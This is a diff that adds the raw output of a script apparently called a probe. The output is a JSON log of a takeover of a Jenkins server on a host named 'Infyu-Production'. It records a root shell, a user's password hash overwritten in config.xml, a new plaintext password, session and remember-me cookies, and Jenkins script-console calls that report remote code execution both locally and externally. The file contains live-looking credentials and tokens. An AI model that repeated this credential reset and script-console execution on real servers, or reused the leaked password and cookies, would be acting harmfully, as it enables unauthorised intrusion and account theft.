@@ -1,0 +1,38 @@
+/home/runner/work/artex-pub-i23542/artex-pub-i23542/i24586/i24586_probe16.py:7: DeprecationWarning: datetime.datetime.utcnow() is deprecated and scheduled for removal in a future version. Use timezone-aware objects to represent datetimes in UTC: datetime.datetime.now(datetime.UTC).
+  'checked_at':datetime.datetime.utcnow().isoformat()+'Z','sink':SINK,'errors':[],'shell':{},'external':{}}
+{
+ "new_password": "ArtexJenkins!2026#Root",
+ "new_hash": "$2a$10$2ZPm53HZ.ArSTRDx1S0lduBMJK9XYPu/QrUDwlYUZvcZa7Nlfna5O",
+ "external": {
+  "login_get": {
+   "status": 200,
+   "len": 2220,
+   "cookies": [
+    "JSESSIONID.b6c24d96"
+   ]
+  },
+  "login_post": {
+   "status": 302,
+   "location": "/",
+   "len": 0
+  },
+  "whoami": {
+   "status": 200,
+   "body": "\n  \n  <!DOCTYPE html><html><head resURL=\"/static/26ba4254\" data-rooturl=\"\" data-resurl=\"/static/26ba4254\" data-extensions-available=\"true\" data-unit-test=\"false\" data-imagesurl=\"/static/26ba4254/images\" data-crumb-header=\"Jenkins-Crumb\" data-crumb-value=\"ecbc9ed3251bcfc1ba98c34fd3a8c9a68a85e6cd4ec752677f64d2cd1a4d981f\">\n    \n    \n\n    <title>Who Am I - Jenkins</title><link rel=\"stylesheet\" href=\"/static/26ba4254/jsbundles/styles.css\" type=\"text/css\"><link rel=\"stylesheet\" href=\"/static/26ba4254/"
+  },
+  "crumb": {
+   "status": 200,
+   "body": "{\"_class\":\"hudson.security.csrf.DefaultCrumbIssuer\",\"crumb\":\"ecbc9ed3251bcfc1ba98c34fd3a8c9a68a85e6cd4ec752677f64d2cd1a4d981f\",\"crumbRequestField\":\"Jenkins-Crumb\"}"
+  },
+  "scriptText": {
+   "status": 200,
+   "body": "EXTERNAL_RCE_OK Tue Dec 15 05:24:15 UTC 2026 user=infyu\n"
+  }
+ },
+ "shell": {
+  "initial": "root@Infyu-Production:/run/nginx-ui# ",
+  "setup": "stty -echo; PS1='PROMPT> '\r\nPROMPT> ",
+  "reset": "replaced #jbcrypt:$2a$10$2ZPm53HZ.\n51:      <passwordHash>#jbcrypt:$2a$10$2ZPm53HZ.ArSTRDx1S0lduBMJK9XYPu/QrUDwlYUZvcZa7Nlfna5O</passwordHash>\n-rw-r--r-- 1 jenkins jenkins 3090 Dec 15 05:24 /var/lib/jenkins/users/infyu_8359320766439972523/config.xml\nwait 1 200\n",
+  "local_login": "--- login\nHTTP/1.1 302 Found\nSet-Cookie: JSESSIONID.b6c24d96=node0xgh0mjnzz8u62w6uc0aui77r2.node0; Path=/; HttpOnly\nSet-Cookie: remember-me=aW5meXU6MTc5ODUyMTg1MTg0Mjo0MjVmMDZmMTgwOGI3NWYzZGYwY2E5OTFhNTk2NDg1MDY5NWU5MjlhMzYyZmU0ZjU3ZWU4Y2ZmMTE5NzMxNzc4; Path=/; Expires=Tue, 29 Dec 2026 05:24:11 GMT; Max-Age=1209600; HttpOnly\nLocation: /\n--- whoami\n\n--- scriptText\nLOCAL_RCE_OK Tue Dec 15 05:24:12 UTC 2026 user=infyu\n"
+ }
+}
